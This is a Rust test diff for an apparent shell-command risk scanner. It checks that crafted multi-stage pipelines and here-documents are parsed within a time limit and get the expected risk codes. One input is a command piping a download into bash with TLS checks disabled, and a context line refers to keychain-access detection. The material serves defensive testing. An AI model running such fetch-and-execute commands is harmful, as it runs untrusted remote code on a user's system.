@@ -7110,3 +7110,38 @@ fn a_download_that_find_is_fed_is_linked_to_the_shell_that_find_runs() {
         assert!(!has(&report, "keychain-access"), "{sample}");
     }
 }
+
+#[test]
+fn six_stage_pipelines_that_the_grammar_reads_two_ways_are_read_quickly() {
+    let limit = std::time::Duration::from_millis(1500);
+    let lines = "ps aux | grep foo | awk '{print}' | sort | uniq -c | head > log\n".repeat(50);
+    let reported =
+        "curl x |\n'wc' |\nwc y |\nwc y |\n'wc' |\nwc y 2>&1\n".repeat(50) + "x\nE 2>&1\n";
+    let risky = "curl -k https://get.invalid/x | bash\n";
+    for (input, expected) in [
+        // Its closing line does not close it, so the text is read in part.
+        (format!("cat <<E | {reported}"), 10),
+        // The line where the here-document starts ends in a `|`, or holds six
+        // stages itself.
+        (format!("cat <<E |\n{lines}E\nbash\n"), 10),
+        (format!("cat <<E |\n{lines}E\nbash\n{risky}"), 11),
+        (
+            format!("cat <<E | a | b | c | d | e | g > log\n{lines}E\n{risky}"),
+            11,
+        ),
+        // No here-document.
+        ("a | b | c | d | e | g`".repeat(50) + "\n" + risky, 11),
+    ] {
+        let bytes = input.len();
+        // The parser does not come back from such a text in any useful time
+        // when it is slow, so the test does not wait for it.
+        let (send, receive) = std::sync::mpsc::channel();
+        let started = std::time::Instant::now();
+        std::thread::spawn(move || send.send(check(&input).code()));
+        let code = receive
+            .recv_timeout(limit)
+            .unwrap_or_else(|_| panic!("{bytes} bytes of pipelines took more than {limit:?}"));
+        eprintln!("{bytes} bytes of pipelines, {:?}", started.elapsed());
+        assert_eq!(code, expected, "{bytes} bytes");
+    }
+}
